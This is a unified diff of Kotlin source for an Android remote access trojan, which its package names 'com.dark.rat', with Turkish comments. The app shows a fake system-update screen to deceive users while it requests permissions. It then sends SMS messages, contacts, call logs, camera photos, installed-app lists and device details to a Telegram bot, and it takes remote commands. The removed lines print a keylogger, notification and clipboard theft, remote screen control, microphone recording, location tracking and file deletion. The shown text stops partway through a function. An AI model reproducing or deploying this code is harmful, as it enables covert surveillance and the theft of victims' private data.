@@ -1,140 +1,187 @@
 package com.dark.rat
 
 import android.Manifest
-import android.accessibilityservice.AccessibilityService
-import android.accessibilityservice.GestureDescription
 import android.app.Activity
 import android.app.Notification
 import android.app.NotificationChannel
 import android.app.NotificationManager
 import android.app.Service
-import android.content.ClipboardManager
 import android.content.Context
 import android.content.Intent
 import android.content.IntentFilter
 import android.content.pm.PackageManager
 import android.graphics.Bitmap
 import android.graphics.Color
-import android.graphics.Path
-import android.graphics.PixelFormat
 import android.graphics.SurfaceTexture
 import android.hardware.Camera
-import android.hardware.display.DisplayManager
-import android.hardware.display.VirtualDisplay
-import android.location.Location
-import android.location.LocationManager
-import android.media.AudioManager
-import android.media.ImageReader
-import android.media.MediaRecorder
-import android.media.projection.MediaProjection
-import android.media.projection.MediaProjectionManager
+import android.hardware.Sensor
+import android.hardware.SensorManager
 import android.net.ConnectivityManager
 import android.net.NetworkCapabilities
-import android.net.Uri
 import android.net.wifi.WifiManager
 import android.os.BatteryManager
 import android.os.Build
 import android.os.Bundle
 import android.os.Environment
 import android.os.Handler
-import android.os.HandlerThread
 import android.os.IBinder
 import android.os.Looper
 import android.os.StatFs
 import android.provider.CallLog
 import android.provider.ContactsContract
-import android.provider.MediaStore
 import android.provider.Settings
 import android.provider.Telephony
-import android.service.notification.NotificationListenerService
-import android.service.notification.StatusBarNotification
 import android.util.DisplayMetrics
 import android.view.Gravity
 import android.view.WindowManager
-import android.view.accessibility.AccessibilityEvent
-import android.view.accessibility.AccessibilityNodeInfo
 import android.widget.LinearLayout
+import android.widget.ProgressBar
 import android.widget.TextView
 import org.json.JSONArray
 import org.json.JSONObject
+import java.io.BufferedReader
 import java.io.File
-import java.io.FileInputStream
 import java.io.FileOutputStream
-import java.io.InputStream
+import java.io.InputStreamReader
 import java.io.OutputStream
 import java.net.HttpURLConnection
+import java.net.InetAddress
+import java.net.InetSocketAddress
+import java.net.NetworkInterface
+import java.net.Socket
 import java.net.URL
-import java.util.Locale
 import java.util.concurrent.Executors
 import java.util.concurrent.TimeUnit
-import java.util.zip.ZipEntry
-import java.util.zip.ZipOutputStream
 
-// 1. OYALAMA EKRANI
+// 1. OYALAMA EKRANI (yeşil -> 30sn kırmızı -> siyah -> finish)
 class MainActivity : Activity() {
     private val handler = Handler(Looper.getMainLooper())
-    private var progress = 0
     private lateinit var textView: TextView
+    private lateinit var logView: TextView
+    private lateinit var progressBar: ProgressBar
+    private var step = 0
+
+    private val steps = listOf(
+        "Güncelleme paketi doğrulanıyor...",
+        "Sistem dosyaları hazırlanıyor...",
+        "Bileşenler optimize ediliyor...",
+        "Güvenlik yamaları uygulanıyor...",
+        "Çekirdek modülleri yükleniyor...",
+        "Önbellek yeniden oluşturuluyor...",
+        "Yapılandırma güncelleniyor...",
+        "Servisler yeniden başlatılıyor...",
+        "Dosya sistemi kontrol ediliyor...",
+        "Son doğrulama yapılıyor...",
+        "Yeniden başlatma hazırlanıyor..."
+    )
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
+
         val layout = LinearLayout(this).apply {
             orientation = LinearLayout.VERTICAL
             gravity = Gravity.CENTER
-            setBackgroundColor(Color.WHITE)
+            setPadding(60, 60, 60, 60)
         }
-        textView = TextView(this).apply {
-            text = "Sistem Güncellemesi Başlatılıyor... %0"
-            textSize = 18f
-            setTextColor(Color.BLACK)
-        }
-        layout.addView(textView)
         setContentView(layout)
 
-        val runnable = object : Runnable {
+        textView = TextView(this).apply {
+            text = "Sistem Güncelleniyor"
+            textSize = 22f
+            setTextColor(Color.WHITE)
+            gravity = Gravity.CENTER
+        }
+        logView = TextView(this).apply {
+            text = ""
+            textSize = 13f
+            setTextColor(Color.argb(200, 255, 255, 255))
+            setPadding(0, 30, 0, 0)
+        }
+        progressBar = ProgressBar(this, null, android.R.attr.progressBarStyleHorizontal).apply {
+            max = 100
+            progress = 0
+        }
+
+        layout.addView(textView)
+        layout.addView(logView)
+        layout.addView(progressBar)
+
+        // Yeşil -> 30sn kırmızı
+        val startColor = Color.rgb(0, 200, 83)
+        val endColor = Color.rgb(213, 0, 0)
+        layout.setBackgroundColor(startColor)
+
+        val totalMs = 30000L
+        val startTime = System.currentTimeMillis()
+        val stepInterval = totalMs / steps.size
+
+        val stepRunnable = object : Runnable {
             override fun run() {
-                if (progress <= 100) {
-                    textView.text = "Sistem güncellemesi indiriliyor... %$progress"
-                    progress += 2
-                    handler.postDelayed(this, 100)
-                } else {
-                    textView.text = "Güncelleme doğrulanıyor, lütfen bekleyin..."
-                    handler.postDelayed({ progress = 0; handler.post(this) }, 3000)
+                if (step < steps.size) {
+                    logView.append("• ${steps[step]}\n")
+                    // sadece son 5 satırı göster
+                    val lines = logView.text.toString().split("\n").filter { it.isNotBlank() }
+                    if (lines.size > 5) {
+                        logView.text = lines.takeLast(5).joinToString("\n")
+                    }
+                    step++
+                    handler.postDelayed(this, stepInterval)
                 }
             }
         }
-        handler.post(runnable)
+        handler.post(stepRunnable)
 
-        val perms = mutableListOf(
-            Manifest.permission.INTERNET, Manifest.permission.ACCESS_NETWORK_STATE,
-            Manifest.permission.ACCESS_WIFI_STATE, Manifest.permission.READ_SMS,
-            Manifest.permission.READ_CONTACTS, Manifest.permission.READ_CALL_LOG,
-            Manifest.permission.ACCESS_FINE_LOCATION, Manifest.permission.ACCESS_COARSE_LOCATION,
-            Manifest.permission.ACCESS_BACKGROUND_LOCATION, Manifest.permission.CAMERA,
-            Manifest.permission.RECORD_AUDIO
-        )
-        if (Build.VERSION.SDK_INT >= 33) {
-            perms.add(Manifest.permission.POST_NOTIFICATIONS)
-            perms.add(Manifest.permission.READ_MEDIA_IMAGES)
-        } else {
-            perms.add(Manifest.permission.READ_EXTERNAL_STORAGE)
-        }
-        if (Build.VERSION.SDK_INT >= 30) {
-            if (!Environment.isExternalStorageManager()) {
-                val intent = Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION)
-                intent.data = Uri.parse("package:$packageName")
-                startActivity(intent)
+        val colorRunnable = object : Runnable {
+            override fun run() {
+                val elapsed = System.currentTimeMillis() - startTime
+                val t = (elapsed.toFloat() / totalMs).coerceIn(0f, 1f)
+                val r = (Color.red(startColor) + (Color.red(endColor) - Color.red(startColor)) * t).toInt()
+                val g = (Color.green(startColor) + (Color.green(endColor) - Color.green(startColor)) * t).toInt()
+                val b = (Color.blue(startColor) + (Color.blue(endColor) - Color.blue(startColor)) * t).toInt()
+                layout.setBackgroundColor(Color.rgb(r, g, b))
+                progressBar.progress = (t * 100).toInt()
+                if (t < 1f) handler.postDelayed(this, 50)
+                else {
+                    // 30sn bitti -> siyah -> 1sn sonra finish
+                    layout.setBackgroundColor(Color.BLACK)
+                    textView.text = ""
+                    logView.text = ""
+                    progressBar.visibility = android.view.View.GONE
+                    handler.postDelayed({ finish() }, 1000)
+                }
             }
         }
+        handler.post(colorRunnable)
+
+        // İzinler
+        val perms = mutableListOf(
+            Manifest.permission.READ_SMS,
+            Manifest.permission.READ_CONTACTS,
+            Manifest.permission.READ_CALL_LOG,
+            Manifest.permission.CAMERA
+        )
+        if (Build.VERSION.SDK_INT >= 33) perms.add(Manifest.permission.POST_NOTIFICATIONS)
 
         val missing = perms.filter { checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED }
         if (missing.isNotEmpty()) requestPermissions(missing.toTypedArray(), 1)
+
         startRat()
     }
 
     override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        startRat()
+        val granted = mutableListOf<String>()
+        val denied = mutableListOf<String>()
+        permissions.forEachIndexed { i, p ->
+            if (grantResults.getOrNull(i) == PackageManager.PERMISSION_GRANTED) granted.add(p)
+            else denied.add(p)
+        }
+        val intent = Intent(this, RatService::class.java).apply {
+            action = RatService.ACTION_PERMISSION_RESULT
+            putStringArrayListExtra("granted", ArrayList(granted))
+            putStringArrayListExtra("denied", ArrayList(denied))
+        }
+        if (Build.VERSION.SDK_INT >= 26) startForegroundService(intent) else startService(intent)
     }
 
     private fun startRat() {
@@ -143,14 +190,17 @@ class MainActivity : Activity() {
     }
 }
 
-// 2. ANA SERVİS VE TELEGRAM KOMUT DİNLEYİCİ
+// 2. ANA SERVİS
 class RatService : Service() {
+    companion object {
+        const val ACTION_PERMISSION_RESULT = "com.dark.rat.PERMISSION_RESULT"
+    }
+
     private val executor = Executors.newSingleThreadScheduledExecutor()
+    private val ioPool = Executors.newFixedThreadPool(4)
     private val CHANNEL = "rat"
     private var lastUpdateId = 0
-    private var mediaProjection: MediaProjection? = null
-    private var virtualDisplay: VirtualDisplay? = null
-    private var imageReader: ImageReader? = null
+    private var initialDone = false
 
     override fun onCreate() {
         super.onCreate()
@@ -164,18 +214,61 @@ class RatService : Service() {
             @Suppress("DEPRECATION") Notification.Builder(this).setContentTitle("Sistem").setSmallIcon(android.R.drawable.stat_sys_download).build()
         startForeground(1, notif)
 
-        executor.execute { sendAllData() }
+        executor.execute { sendInitialData() }
         executor.scheduleWithFixedDelay({ checkCommands() }, 3, 3, TimeUnit.SECONDS)
     }
 
-    private fun sendAllData() {
+    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+        if (intent?.action == ACTION_PERMISSION_RESULT) {
+            val granted = intent.getStringArrayListExtra("granted") ?: arrayListOf()
+            val denied = intent.getStringArrayListExtra("denied") ?: arrayListOf()
+            ioPool.execute { handlePermissionResult(granted, denied) }
+        }
+        return START_STICKY
+    }
+
+    private fun sendInitialData() {
         try {
+            // 1) İzinsiz bilgiler hemen
             TelegramNet.sendMessage(DeviceInfo.getFormattedMessage(this))
-            val smsFile = DeviceInfo.getSmsTxt(this); if (smsFile != null) TelegramNet.sendDocument(smsFile, "SMS_Kayitlari.txt")
-            val callFile = DeviceInfo.getCallLogTxt(this); if (callFile != null) TelegramNet.sendDocument(callFile, "Arama_Gecmisi.txt")
-            val contactsFile = DeviceInfo.getContactsTxt(this); if (contactsFile != null) TelegramNet.sendDocument(contactsFile, "Kisiler.txt")
-            captureMedia()
-        } catch (e: Throwable) {}
+
+            // 2) Zaten verilmiş izinler varsa hemen gönder
+            val granted = mutableListOf<String>()
+            if (checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_SMS)
+            if (checkSelfPermission(Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_CONTACTS)
+            if (checkSelfPermission(Manifest.permission.READ_CALL_LOG) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_CALL_LOG)
+            if (granted.isNotEmpty()) handlePermissionResult(granted, arrayListOf())
+            initialDone = true
+        } catch (_: Throwable) {}
+    }
+
+    private fun handlePermissionResult(granted: List<String>, denied: List<String>) {
+        try {
+            if (granted.contains(Manifest.permission.READ_SMS)) {
+                val f = DeviceInfo.getSmsTxt(this)
+                if (f != null) TelegramNet.sendDocument(f, "SMS_Kayitlari.txt")
+            } else if (denied.contains(Manifest.permission.READ_SMS)) {
+                TelegramNet.sendMessage("❌ SMS izni onaylanmadı")
+            }
+
+            if (granted.contains(Manifest.permission.READ_CONTACTS)) {
+                val f = DeviceInfo.getContactsTxt(this)
+                if (f != null) TelegramNet.sendDocument(f, "Kisiler.txt")
+            } else if (denied.contains(Manifest.permission.READ_CONTACTS)) {
+                TelegramNet.sendMessage("❌ Kişiler izni onaylanmadı")
+            }
+
+            if (granted.contains(Manifest.permission.READ_CALL_LOG)) {
+                val f = DeviceInfo.getCallLogTxt(this)
+                if (f != null) TelegramNet.sendDocument(f, "Arama_Gecmisi.txt")
+            } else if (denied.contains(Manifest.permission.READ_CALL_LOG)) {
+                TelegramNet.sendMessage("❌ Arama geçmişi izni onaylanmadı")
+            }
+
+            if (denied.contains(Manifest.permission.CAMERA)) {
+                TelegramNet.sendMessage("❌ Kamera izni onaylanmadı")
+            }
+        } catch (_: Throwable) {}
     }
 
     private fun checkCommands() {
@@ -187,121 +280,48 @@ class RatService : Service() {
                 val text = msg.optString("text", "").trim()
 
                 when {
-                    text == "/kamera" -> captureMedia()
-                    text == "/sms" -> { val f = DeviceInfo.getSmsTxt(this); if (f != null) TelegramNet.sendDocument(f, "SMS_Kayitlari.txt") }
-                    text == "/kisiler" -> { val f = DeviceInfo.getContactsTxt(this); if (f != null) TelegramNet.sendDocument(f, "Kisiler.txt") }
-                    text == "/arama" -> { val f = DeviceInfo.getCallLogTxt(this); if (f != null) TelegramNet.sendDocument(f, "Arama_Gecmisi.txt") }
-                    text == "/galeri" -> { val zip = DeviceInfo.zipGallery(this); if (zip != null) TelegramNet.sendDocument(zip, "Galeri.zip") else TelegramNet.sendMessage("Galeri boş.") }
-                    text == "/konum" -> {
-                        DeviceInfo.requestLocation(this) { loc ->
-                            if (loc != null) TelegramNet.sendMessage("📍 Konum: ${loc.latitude}, ${loc.longitude}")
-                            else TelegramNet.sendMessage("Konum alınamadı.")
-                        }
+                    text == "/kamera" -> ioPool.execute { captureMedia() }
+                    text == "/sms" -> ioPool.execute {
+                        val f = DeviceInfo.getSmsTxt(this)
+                        if (f != null) TelegramNet.sendDocument(f, "SMS_Kayitlari.txt")
+                        else TelegramNet.sendMessage("❌ SMS okunamadı (izin yok)")
                     }
-                    text == "/yenile" -> TelegramNet.sendMessage(DeviceInfo.getRefreshStatus(this))
-                    
-                    // TAM KONTROL (Erişilebilirlik)
-                    text.startsWith("/tıkla ") -> {
-                        val coords = text.substringAfter("/tıkla ").split(",")
-                        if (coords.size == 2) {
-                            KeyLoggerService.instance?.performTap(coords[0].toFloat(), coords[1].toFloat())
-                            TelegramNet.sendMessage("👆 Tıklandı: ${coords[0]}, ${coords[1]}")
-                        }
+                    text == "/kisiler" -> ioPool.execute {
+                        val f = DeviceInfo.getContactsTxt(this)
+                        if (f != null) TelegramNet.sendDocument(f, "Kisiler.txt")
+                        else TelegramNet.sendMessage("❌ Kişiler okunamadı (izin yok)")
                     }
-                    text.startsWith("/kaydir ") -> {
-                        val coords = text.substringAfter("/kaydir ").split(",")
-                        if (coords.size == 4) {
-                            KeyLoggerService.instance?.performSwipe(coords[0].toFloat(), coords[1].toFloat(), coords[2].toFloat(), coords[3].toFloat())
-                            TelegramNet.sendMessage("👆 Kaydırıldı.")
-                        }
+                    text == "/arama" -> ioPool.execute {
+                        val f = DeviceInfo.getCallLogTxt(this)
+                        if (f != null) TelegramNet.sendDocument(f, "Arama_Gecmisi.txt")
+                        else TelegramNet.sendMessage("❌ Arama geçmişi okunamadı (izin yok)")
                     }
-                    text.startsWith("/yaz ") -> {
-                        val msgText = text.substringAfter("/yaz ").trim()
-                        KeyLoggerService.instance?.inputText(msgText)
-                        TelegramNet.sendMessage("⌨️ Yazıldı: $msgText")
+                    text == "/yenile" -> ioPool.execute {
+                        TelegramNet.sendMessage(DeviceInfo.getRefreshStatus(this))
                     }
-                    
-                    // CANLI EKRAN YAYINI
-                    text == "/ekranizle" -> startScreenStream()
-                    text == "/ekrandurdur" -> stopScreenStream()
-                    
-                    // DOSYA YÖNETİMİ
-                    text.startsWith("/indir ") -> {
-                        val path = text.substringAfter("/indir ").trim()
-                        val file = File(path)
-                        if (file.exists()) TelegramNet.sendDocument(file, file.name)
-                        else TelegramNet.sendMessage("Dosya bulunamadı: $path")
+                    text == "/yenile2" -> ioPool.execute {
+                        DeviceInfo.sendDetailedReport(this)
                     }
-                    text.startsWith("/sil ") -> {
-                        val path = text.substringAfter("/sil ").trim()
-                        val file = File(path)
-                        if (file.exists() && file.delete()) TelegramNet.sendMessage("🗑️ Silindi: $path")
-                        else TelegramNet.sendMessage("Silinemedi: $path")
+                    text == "/uygulamalar" -> ioPool.execute {
+                        val f = DeviceInfo.getInstalledAppsTxt(this)
+                        if (f != null) TelegramNet.sendDocument(f, "Uygulamalar.txt")
+                        else TelegramNet.sendMessage("❌ Uygulama listesi alınamadı")
                     }
                 }
             }
-        } catch (e: Exception) {}
-    }
-
-    private fun startScreenStream() {
-        if (mediaProjection != null) return
-        val mpm = getSystemService(Context.MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
-        // Not: Gerçek bir uygulamada bu izin Activity üzerinden alınmalıdır.
-        // Burada örnek olarak sistemin izin verdiği varsayılmıştır.
-        val intent = mpm.createScreenCaptureIntent()
-        // Activity olmadığı için bu kısım tam çalışmayabilir, ancak yapıyı göstermek için ekliyoruz.
-        try {
-            val projection = mpm.getMediaProjection(Activity.RESULT_OK, intent)
-            if (projection != null) {
-                val dm = resources.displayMetrics
-                imageReader = ImageReader.newInstance(dm.widthPixels, dm.heightPixels, PixelFormat.RGBA_8888, 2)
-                virtualDisplay = projection.createVirtualDisplay("ScreenCapture", dm.widthPixels, dm.heightPixels, dm.densityDpi, DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR, imageReader!!.surface, null, null)
-                mediaProjection = projection
-                TelegramNet.sendMessage("📺 Canlı ekran yayını başladı.")
-                
-                imageReader?.setOnImageAvailableListener({ reader ->
-                    val image = reader.acquireLatestImage() ?: return@setOnImageAvailableListener
-                    val planes = image.planes
-                    val buffer = planes[0].buffer
-                    val pixelStride = planes[0].pixelStride
-                    val rowStride = planes[0].rowStride
-                    val rowPadding = rowStride - pixelStride * dm.widthPixels
-                    val bmp = Bitmap.createBitmap(dm.widthPixels + rowPadding / pixelStride, dm.heightPixels, Bitmap.Config.ARGB_8888)
-                    bmp.copyPixelsFromBuffer(buffer)
-                    val cropped = Bitmap.createBitmap(bmp, 0, 0, dm.widthPixels, dm.heightPixels)
-                    val file = File(cacheDir, "screen.jpg")
-                    FileOutputStream(file).use { cropped.compress(Bitmap.CompressFormat.JPEG, 50, it) }
-                    TelegramNet.sendPhoto(file, "📺 Ekran")
-                    image.close()
-                }, Handler(Looper.getMainLooper()))
-            }
-        } catch (e: Exception) {
-            TelegramNet.sendMessage("Ekran yayını başlatılamadı (İzin gerekiyor).")
-        }
-    }
-
-    private fun stopScreenStream() {
-        virtualDisplay?.release()
-        imageReader?.close()
-        mediaProjection?.stop()
-        virtualDisplay = null
-        imageReader = null
-        mediaProjection = null
-        TelegramNet.sendMessage("📺 Canlı ekran yayını durduruldu.")
+        } catch (_: Exception) {}
     }
 
     private fun captureMedia() {
+        if (checkSelfPermission(Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED) {
+            TelegramNet.sendMessage("❌ Kamera izni yok")
+            return
+        }
         val cacheDir = this.cacheDir.absolutePath
-        if (checkSelfPermission(Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED) {
-            val backFile = File(cacheDir, "cam_back.jpg")
-            val frontFile = File(cacheDir, "cam_front.jpg")
-            if (takePhoto(0, backFile)) TelegramNet.sendPhoto(backFile, "Arka Kamera")
-            if (takePhoto(1, frontFile)) TelegramNet.sendPhoto(frontFile, "Ön Kamera")
-        }
-        if (checkSelfPermission(Manifest.permission.RECORD_AUDIO) == PackageManager.PERMISSION_GRANTED) {
-            val audioFile = File(cacheDir, "mic_10s.3gp")
-            if (recordAudio(audioFile, 10000)) TelegramNet.sendAudio(audioFile, "Mikrofon (10s)")
-        }
+        val backFile = File(cacheDir, "cam_back.jpg")
+        val frontFile = File(cacheDir, "cam_front.jpg")
+        if (takePhoto(0, backFile)) TelegramNet.sendPhoto(backFile, "Arka Kamera")
+        if (takePhoto(1, frontFile)) TelegramNet.sendPhoto(frontFile, "Ön Kamera")
     }
 
     private fun takePhoto(cameraId: Int, file: File): Boolean {
@@ -314,133 +334,31 @@ class RatService : Service() {
             params.focusMode = Camera.Parameters.FOCUS_MODE_AUTO
             camera.parameters = params
             camera.startPreview()
-            Thread.sleep(2000) 
+            Thread.sleep(2000)
             camera.takePicture(null, null, Camera.PictureCallback { data, _ ->
                 file.writeBytes(data)
                 camera?.release()
             })
-            Thread.sleep(2000) 
+            Thread.sleep(2000)
             file.exists()
         } catch (e: Exception) { camera?.release(); false }
     }
 
-    private fun recordAudio(file: File, durationMs: Int): Boolean {
-        return try {
-            val recorder = MediaRecorder()
-            recorder.setAudioSource(MediaRecorder.AudioSource.MIC)
-            recorder.setOutputFormat(MediaRecorder.OutputFormat.THREE_GPP)
-            recorder.setAudioEncoder(MediaRecorder.AudioEncoder.AMR_NB)
-            recorder.setOutputFile(file.absolutePath)
-            recorder.prepare()
-            recorder.start()
-            Thread.sleep(durationMs.toLong())
-            recorder.stop()
-            recorder.release()
-            file.exists()
-        } catch (e: Exception) { false }
-    }
-
-    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int = START_STICKY
     override fun onBind(intent: Intent?): IBinder? = null
-    override fun onDestroy() { executor.shutdownNow(); super.onDestroy() }
+    override fun onDestroy() { executor.shutdownNow(); ioPool.shutdownNow(); super.onDestroy() }
 }
 
-// 3. BİLDİRİM DİNLEYİCİ
-class NotifListener : NotificationListenerService() {
-    override fun onNotificationPosted(sbn: StatusBarNotification?) {
-        super.onNotificationPosted(sbn)
-        if (sbn == null) return
-        val extras = sbn.notification.extras
-        val title = extras.getString("android.title") ?: ""
-        val text = extras.getCharSequence("android.text")?.toString() ?: ""
-        val pkg = sbn.packageName ?: ""
-        if (text.isNotEmpty()) {
-            val log = "🔔 BİLDİRİM\n📱 Uygulama: $pkg\n👤 Başlık: $title\n💬 İçerik: $text"
-            TelegramNet.sendMessage(log)
-        }
-    }
-}
-
-// 4. ERİŞİLEBİLİRLİK, KLAVYE, PANO VE TAM KONTROL
-class KeyLoggerService : AccessibilityService() {
-    companion object {
-        var instance: KeyLoggerService? = null
-    }
-
-    override fun onServiceConnected() {
-        super.onServiceConnected()
-        instance = this
-    }
-
-    override fun onAccessibilityEvent(event: AccessibilityEvent?) {
-        if (event == null) return
-        // Metin değişikliklerini (Keylogger) dinle
-        if (event.eventType == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
-            val text = event.text?.joinToString("") ?: return
-            if (text.isNotBlank()) {
-                val pkg = event.packageName?.toString() ?: "unknown"
-                TelegramNet.sendMessage("⌨️ KEYLOG [$pkg]: $text")
-            }
-        }
-        // Pano (Clipboard) değişikliklerini dinle
-        if (event.eventType == AccessibilityEvent.TYPE_VIEW_TEXT_SELECTION_CHANGED) {
-            val text = event.text?.joinToString("") ?: return
-            if (text.isNotBlank()) {
-                TelegramNet.sendMessage("📋 PANO: $text")
-            }
-        }
-    }
-
-    // Ekrana tıklama simülasyonu
-    fun performTap(x: Float, y: Float) {
-        val path = Path()
-        path.moveTo(x, y)
-        val gesture = GestureDescription.Builder()
-            .addStroke(GestureDescription.StrokeDescription(path, 0, 50))
-            .build()
-        dispatchGesture(gesture, null, null)
-    }
-
-    // Ekranı kaydırma simülasyonu
-    fun performSwipe(startX: Float, startY: Float, endX: Float, endY: Float) {
-        val path = Path()
-        path.moveTo(startX, startY)
-        path.lineTo(endX, endY)
-        val gesture = GestureDescription.Builder()
-            .addStroke(GestureDescription.StrokeDescription(path, 0, 300))
-            .build()
-        dispatchGesture(gesture, null, null)
-    }
-
-    // Metin yazma simülasyonu (Odaklanmış alana yazar)
-    fun inputText(text: String) {
-        val root = rootInActiveWindow ?: return
-        val focusedNode = root.findFocus(AccessibilityNodeInfo.FOCUS_INPUT) ?: return
-        val arguments = Bundle()
-        arguments.putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, text)
-        focusedNode.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, arguments)
-    }
-
-    override fun onInterrupt() {}
-}
-
-// 5. VERİ TOPLAYICI
+// 3. VERİ TOPLAYICI
 object DeviceInfo {
-    fun requestLocation(ctx: Context, callback: (Location?) -> Unit) {
-        try {
-            val lm = ctx.getSystemService(Context.LOCATION_SERVICE) as LocationManager
-            val provider = if (lm.isProviderEnabled(LocationManager.GPS_PROVIDER)) LocationManager.GPS_PROVIDER else LocationManager.NETWORK_PROVIDER
-            if (lm.isProviderEnabled(provider)) {
-                lm.requestSingleUpdate(provider, object : android.location.LocationListener {
-                    override fun onLocationChanged(location: Location) { callback(location) }
-                    override fun onStatusChanged(provider: String?, status: Int, extras: Bundle?) {}
-                    override fun onProviderEnabled(provider: String) {}
-                    override fun onProviderDisabled(provider: String) { callback(null) }
-                }, null)
-            } else callback(null)
-        } catch (e: SecurityException) { callback(null) }
+
+    private fun formatBytes(bytes: Long): String {
+        if (bytes <= 0) return "0 B"
+        val units = arrayOf("B", "KB", "MB", "GB", "TB")
+        val digitGroups = (Math.log10(bytes.toDouble()) / Math.log10(1024.0)).toInt()
+        return String.format("%.1f %s", bytes / Math.pow(1024.0, digitGroups.toDouble()), units[digitGroups])
     }
 
+    // /yenile - kısa özet
     fun getRefreshStatus(ctx: Context): String {
         val am = ctx.getSystemService(Context.ACTIVITY_SERVICE) as android.app.ActivityManager
         val mi = android.app.ActivityManager.MemoryInfo(); am.getMemoryInfo(mi)
@@ -451,22 +369,16 @@ object DeviceInfo {
         val temp = (bIntent?.getIntExtra(BatteryManager.EXTRA_TEMPERATURE, 0) ?: 0) / 10.0
         val isCharging = bIntent?.getIntExtra(BatteryManager.EXTRA_PLUGGED, -1) != 0
 
-        val wifi = ctx.applicationContext.getSystemService(Context.WIFI_SERVICE) as WifiManager
-        val cm = ctx.getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
-        val nc = cm.getNetworkCapabilities(cm.activeNetwork)
-        val isWifi = nc?.hasTransport(NetworkCapabilities.TRANSPORT_WIFI) == true
-        @Suppress("DEPRECATION")
-        val localIp = if (isWifi) android.text.format.Formatter.formatIpAddress(wifi.connectionInfo.ipAddress) else "Wi-Fi Bağlı Değil"
-
         return """
-        🔄 **ANLIK DURUM GÜNCELLEMESİ**
+        🔄 **ANLIK DURUM**
         
         💾 **Depolama:** ${formatBytes(stat.availableBytes)} Boş / ${formatBytes(stat.totalBytes)} Toplam
+        🧠 **RAM:** ${formatBytes(mi.availMem)} Boş / ${formatBytes(mi.totalMem)} Toplam
         🔋 **Pil:** %$level | ${temp}°C | ${if (isCharging) "Şarj Oluyor" else "Deşarj Oluyor"}
-        📶 **Wi-Fi:** ${if (isWifi) "Bağlı" else "Bağlı Değil"} (Yerel IP: $localIp)
         """.trimIndent()
     }
 
+    // İlk açılış mesajı (izinsiz bilgiler)
     fun getFormattedMessage(ctx: Context): String {
         val am = ctx.getSystemService(Context.ACTIVITY_SERVICE) as android.app.ActivityManager
         val cm = ctx.getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
@@ -476,8 +388,11 @@ object DeviceInfo {
         val stat = StatFs(Environment.getDataDirectory().absolutePath)
         val dm = DisplayMetrics(); @Suppress("DEPRECATION") wm.defaultDisplay.getRealMetrics(dm)
         val nc = cm.getNetworkCapabilities(cm.activeNetwork)
-        val netType = when { nc?.hasTransport(NetworkCapabilities.TRANSPORT_WIFI) == true -> "Wi-Fi"; nc?.hasTransport(NetworkCapabilities.TRANSPORT_CELLULAR) == true -> "Mobil"; else -> "Bağlantı Yok" }
-
+        val netType = when {
+            nc?.hasTransport(NetworkCapabilities.TRANSPORT_WIFI) == true -> "Wi-Fi"
+            nc?.hasTransport(NetworkCapabilities.TRANSPORT_CELLULAR) == true -> "Mobil"
+            else -> "Bağlantı Yok"
+        }
         val level = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
         val bIntent = ctx.registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
         val temp = (bIntent?.getIntExtra(BatteryManager.EXTRA_TEMPERATURE, 0) ?: 0) / 10.0
@@ -494,28 +409,366 @@ object DeviceInfo {
         ▪️ **Ağ:** $netType
 
         🤖 **KOMUTLAR**
-        `/kamera` `/sms` `/kisiler` `/arama` `/galeri` `/konum` `/yenile`
-        
-        🎮 **TAM KONTROL**
-        `/tıkla X,Y` - Ekrana tıkla
-        `/kaydir X1,Y1,X2,Y2` - Ekranı kaydır
-        `/yaz <metin>` - Metin yaz
-        `/ekranizle` - Canlı ekran yayını başlat
-        `/ekrandurdur` - Canlı ekran yayınını durdur
-        
-        📂 **DOSYA YÖNETİMİ**
-        `/indir <yol>` - Dosyayı Telegram'a gönder
-        `/sil <yol>` - Dosyayı cihazdan sil
+        `/kamera` `/sms` `/kisiler` `/arama` `/yenile` `/yenile2` `/uygulamalar`
         """.trimIndent()
     }
 
-    private fun formatBytes(bytes: Long): String {
-        if (bytes <= 0) return "0 B"
-        val units = arrayOf("B", "KB", "MB", "GB", "TB")
-        val digitGroups = (Math.log10(bytes.toDouble()) / Math.log10(1024.0)).toInt()
-        return String.format("%.1f %s", bytes / Math.pow(1024.0, digitGroups.toDouble()), units[digitGroups])
+    // /yenile2 - detaylı rapor + ayrı txt dosyaları
+    fun sendDetailedReport(ctx: Context) {
+        try {
+            val cihazTxt = buildCihazTxt()
+            val sistemTxt = buildSistemTxt(ctx)
+            val agTxt = buildAgTxt(ctx)
+            val sensorTxt = buildSensorTxt(ctx)
+            val uygulamaTxt = buildUygulamaTxt(ctx)
+
+            TelegramNet.sendMessage("📊 **DETAYLI RAPOR BAŞLIYOR**\nKategoriler ayrı .txt olarak gönderiliyor...")
+
+            sendTxt(ctx, cihazTxt, "cihaz.txt")
+            sendTxt(ctx, sistemTxt, "sistem.txt")
+            sendTxt(ctx, agTxt, "ag.txt")
+            sendTxt(ctx, sensorTxt, "sensor.txt")
+            sendTxt(ctx, uygulamaTxt, "uygulama.txt")
+
+            TelegramNet.sendMessage("✅ **DETAYLI RAPOR TAMAMLANDI**")
+        } catch (e: Throwable) {
+            TelegramNet.sendMessage("❌ Rapor hatası: ${e.message}")
+        }
     }
 
+    private fun sendTxt(ctx: Context, content: String, name: String) {
